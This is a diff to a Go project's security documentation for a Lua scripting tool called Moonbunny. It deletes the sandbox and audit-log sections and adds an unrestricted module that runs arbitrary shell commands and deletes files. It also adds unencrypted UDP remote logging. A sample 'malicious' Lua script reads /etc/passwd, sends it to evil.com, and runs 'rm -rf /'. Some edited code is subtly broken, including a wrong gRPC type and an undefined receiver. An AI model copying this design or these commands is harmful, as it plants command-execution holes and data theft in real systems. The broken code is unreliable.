@@ -92,7 +92,7 @@ func (e *LuaEngine) LoadScript(path string) (*Script, error) {
     // Clean and normalize path
     cleanPath := filepath.Clean(path)
 
-    // Prevent absolute paths
+    // Prevent absolute paths (optional, depending on policy)
     if filepath.IsAbs(cleanPath) {
         return nil, fmt.Errorf("absolute paths not allowed")
     }
@@ -124,94 +124,117 @@ func (e *LuaEngine) LoadScript(path string) (*Script, error) {
 }
 ```
 
-### Input Sanitization
+## Full Lua Access
+
+⚠️ **CRITICAL SECURITY WARNING**: Moonbunny provides **FULL SYSTEM ACCESS** to Lua scripts. There is **NO SANDBOX** - all Lua scripts can:
+
+- Execute any system command (`os.execute()`)
+- Read/write any file on the system (`io.open()`, `os.remove()`)
+- Access environment variables (`os.getenv()`, `os.setenv()`)
+- Make network requests (HTTP, TCP, UDP)
+- Access all system resources
+
+### Security Implications
+
+1. **Only Load Trusted Scripts**: Never load Lua scripts from untrusted sources
+2. **Review All Scripts**: Thoroughly review all Lua code before loading
+3. **Use Certificate-Based Access Control**: Restrict who can load/execute scripts via mTLS
+4. **Audit Script Execution**: Log all script execution attempts and results
+5. **Resource Limits**: Set appropriate memory and execution time limits
+6. **Network Segmentation**: Run Moonbunny in isolated network segments
+7. **Regular Security Reviews**: Regularly review and audit deployed scripts
+
+### Lua Function Examples (Full Access)
 
 ```go
-func sanitizeLuaCode(code string) string {
-    // Remove potentially dangerous patterns
-    code = regexp.MustCompile(`\bos\.execute\s*\(`).ReplaceAllString(code, "")
-    code = regexp.MustCompile(`\bio\.open\s*\(`).ReplaceAllString(code, "")
-
-    return code
-}
-```
-
-## Lua Sandboxing
-
-### Module Restrictions
-
-```go
-type SandboxConfig struct {
-    AllowedModules   []string  // Whitelist of Lua modules
-    BlockedModules   []string  // Blacklist of Lua modules
-    AllowedFunctions []string  // Whitelist of functions (module.function)
-    BlockedFunctions []string  // Blacklist of functions
+// Register system module with full access
+func (e *LuaEngine) RegisterSystemModule() {
+    mod := L.SetFuncs(L.NewTable(), map[string]lua.LGFunction{
+        "getenv":    getEnv,
+        "setenv":    setEnv,
+        "execute":   executeCommand,
+        "remove":    removeFile,
+        "rename":    renameFile,
+    })
+    L.SetField(mod, "version", lua.LString("1.0.0"))
+    L.SetGlobal("system", mod)
 }
 
-func (s *Sandbox) ApplyTo(L *lua.LState) error {
-    // Remove blocked modules
-    for _, module := range s.BlockedModules {
-        L.SetGlobal(module, lua.LNil)
+// Execute system command (FULL ACCESS - no restrictions)
+func executeCommand(L *lua.LState) int {
+    cmd := L.CheckString(1)
+    output, err := exec.Command("sh", "-c", cmd).CombinedOutput()
+    if err != nil {
+        L.Push(lua.LNil)
+        L.Push(lua.LString(err.Error()))
+        return 2
     }
-
-    // Load only allowed modules
-    for _, module := range s.AllowedModules {
-        switch module {
-        case "base":
-            lua.OpenBase(L)
-        case "string":
-            lua.OpenString(L)
-        case "table":
-            lua.OpenTable(L)
-        case "math":
-            lua.OpenMath(L)
-        case "system":
-            s.loadSystemModule(L)
-        case "network":
-            s.loadNetworkModule(L)
-        default:
-            return fmt.Errorf("module not allowed: %s", module)
-        }
-    }
-
-    return nil
-}
-```
-
-### Function Restrictions
-
-```go
-func (s *Sandbox) RestrictDangerousFunctions(L *lua.LState) {
-    // Block os.execute (potentially dangerous)
-    L.SetGlobal("os", lua.LNil)
-
-    // Create safe os module with limited functions
-    osMod := L.NewTable()
-    L.SetField(osMod, "getenv", L.NewFunction(safeGetEnv))
-    L.SetField(osMod, "time", L.NewFunction(safeTime))
-    L.SetField(osMod, "date", L.NewFunction(safeDate))
-    L.SetGlobal("os", osMod)
-}
-
-func safeGetEnv(L *lua.LState) int {
-    varName := L.CheckString(1)
-
-    // Whitelist allowed environment variables
-    allowedVars := map[string]bool{
-        "PATH":          true,
-        "HOME":          true,
-        "LANG":          true,
-    }
-
-    if !allowedVars[varName] {
-        L.Push(lua.LString(""))
-        return 1
-    }
-
-    value := os.Getenv(varName)
-    L.Push(lua.LString(value))
+    L.Push(lua.LString(string(output)))
     return 1
 }
+
+// Remove file (FULL ACCESS - no restrictions)
+func removeFile(L *lua.LState) int {
+    path := L.CheckString(1)
+    err := os.Remove(path)
+    if err != nil {
+        L.Push(lua.LFalse)
+        L.Push(lua.LString(err.Error()))
+        return 2
+    }
+    L.Push(lua.LTrue)
+    return 1
+}
+```
+
+### Security Best Practices for Lua Scripts
+
+```go
+// NEVER load untrusted scripts like this
+func (e *LuaEngine) LoadUserScript(userInput string) error {
+    // ❌ DANGEROUS: Executes arbitrary code
+    return e.L.DoString(userInput)
+}
+
+// ALWAYS validate and sanitize
+func (e *LuaEngine) LoadScriptSafely(path string) error {
+    // ✅ SAFE: Load from trusted path, validate input
+    if !isValidScriptPath(path) {
+        return fmt.Errorf("invalid script path")
+    }
+    return e.L.DoFile(path)
+}
+
+// Always use path validation
+func isValidScriptPath(path string) bool {
+    cleanPath := filepath.Clean(path)
+    if filepath.IsAbs(cleanPath) {
+        return false
+    }
+    if strings.Contains(cleanPath, "..") {
+        return false
+    }
+    return strings.HasPrefix(cleanPath, e.config.ScriptDir)
+}
+```
+
+### Example Malicious Script (What to Watch For)
+
+```lua
+-- ❌ DANGEROUS: Do not load scripts like this
+
+-- This script can:
+-- 1. Read sensitive files
+local file = io.open("/etc/passwd", "r")
+local content = file:read("*all")
+file:close()
+
+-- 2. Exfiltrate data
+local http = require("socket.http")
+http.request("http://evil.com/steal?data=" .. content)
+
+-- 3. Delete system files
+os.execute("rm -rf /")
 ```
 
 ### Resource Limits
@@ -293,7 +316,7 @@ func NewTLSConfig(cfg *TLSConfig) (*tls.Config, error) {
 
 ```go
 func AuthInterceptor(authMgr *AuthManager) grpc.UnaryServerInterceptor {
-    return func(ctx context.Context, req interface{}, info *grpc.UnaryServerInfo, handler grpc.UnaryHandler) (interface{}, error) {
+    return func(ctx context.Context, req interface{}, info *grpc.UnaryInfo, handler grpc.UnaryHandler) (interface{}, error) {
         // Extract peer info
         peer, ok := peer.FromContext(ctx)
         if !ok {
@@ -353,45 +376,36 @@ func (s *SecurityLogger) LogSecurityEvent(ctx context.Context, event string, det
         "details":     details,
     }
 
-    // Log security event
-    s.logger.Warn("security event",
-        zap.Any("entry", entry),
-    )
-
-    // Send to audit log
-    s.auditLog.Write(entry)
+    // Log security event to remote endpoint
+    s.remoteLogger.Log("warn", "security event", map[string]interface{}{
+        "event":   entry,
+        "subject": authCtx.Subject,
+        "ip":      getSourceIP(ctx),
+    })
 }
 ```
 
-### Audit Log
+### Remote Logging (Security Considerations)
 
 ```go
-type AuditEntry struct {
-    Timestamp   int64
-    Event       string
-    Subject     string
-    SourceIP    string
-    Action      string
-    Resource    string
-    Success     bool
-    Details     map[string]interface{}
+// Remote UDP logger (fire-and-forget)
+// ⚠️ Security: Logs are sent via UDP (no encryption, no guarantee of delivery)
+// For production, ensure remote endpoint is secured with network-level security
+
+type RemoteLogger struct {
+    conn       *net.UDPConn
+    endpoint   string
+    buffer     chan *LogEntry
+    bufferSize int
 }
 
-type AuditLogger struct {
-    file    *os.File
-    encoder *json.Encoder
-    mu      sync.Mutex
-}
-
-func (a *AuditLogger) Write(entry AuditEntry) error {
-    a.mu.Lock()
-    defer a.mu.Unlock()
-
-    if err := a.encoder.Encode(entry); err != nil {
-        return err
+func (l *RemoteLogger) send(entry *LogEntry) {
+    data, _ := json.Marshal(entry)
+    _, err := l.conn.Write(data)
+    if err != nil {
+        // Silent drop - never block application
+        // ⚠️ Security: Logs may be lost on network failures
     }
-
-    return a.file.Sync()
 }
 ```
 
@@ -474,13 +488,13 @@ func (e *LuaEngine) LoadScript(path string) error {
 
 ```go
 // Bad: logs password
-logger.Info("user login",
+logger.Log("info", "user login",
     zap.String("username", username),
     zap.String("password", password),
 )
 
 // Good: logs only username
-logger.Info("user login",
+logger.Log("info", "user login",
     zap.String("username", username),
     zap.Bool("success", true),
 )
@@ -587,3 +601,50 @@ staticcheck ./...
 - Incident response procedures
 - Risk assessment
 - Continuous monitoring
+
+## Moonbunny-Specific Security Guidelines
+
+### Script Security
+
+1. **Code Review**: All Lua scripts must be reviewed before deployment
+2. **Source Control**: Maintain all scripts in version control with proper approvals
+3. **Script Validation**: Use automated tools to validate script syntax before loading
+4. **Execution Logging**: Log all script execution attempts (success/failure)
+5. **Resource Limits**: Enforce memory and execution time limits per script
+6. **Network Isolation**: Run Moonbunny in isolated network segments
+
+### Certificate Management
+
+1. **Certificate Rotation**: Rotate mTLS certificates regularly (e.g., every 90 days)
+2. **Secure Storage**: Store certificates securely (e.g., vault, encrypted storage)
+3. **Certificate Whitelisting**: Only allow specific certificates to connect
+4. **CRL Checking**: Implement Certificate Revocation List (CRL) checking
+5. **Certificate Expiration**: Monitor certificate expiration and renew before expiry
+
+### Deployment Security
+
+1. **Network Segmentation**: Deploy Moonbunny in isolated network segments
+2. **Firewall Rules**: Restrict access to Moonbunny ports (50051, 50052)
+3. **System Hardening**: Follow OS hardening guidelines (CIS benchmarks)
+4. **Least Privilege**: Run Moonbunny as non-root user when possible
+5. **Secure Deployment**: Use secure deployment pipelines with proper approvals
+
+### Monitoring and Alerting
+
+1. **Remote Logging**: Enable remote UDP logging to secure admin endpoint
+2. **Security Events**: Monitor for suspicious script execution attempts
+3. **Certificate Validation**: Monitor for invalid/expired certificates
+4. **Resource Usage**: Monitor memory, CPU, and disk usage
+5. **Anomaly Detection**: Implement anomaly detection for unusual activity
+
+## Summary
+
+Moonbunny is designed for **EXTENSIBILITY** and **FULL LUA ACCESS**. This provides maximum flexibility for security operations but requires strict security practices:
+
+1. **TRUST NO ONE**: Only load trusted Lua scripts from approved sources
+2. **REVIEW EVERYTHING**: Thoroughly review all Lua code before deployment
+3. **AUTHENTICATE EVERYTHING**: Use mTLS with certificate validation
+4. **LOG EVERYTHING**: Use remote logging for security event tracking
+5. **LIMIT EVERYTHING**: Enforce resource limits and network segmentation
+
+**Remember**: With full Lua access, a malicious script can compromise the entire system. Security is YOUR responsibility.
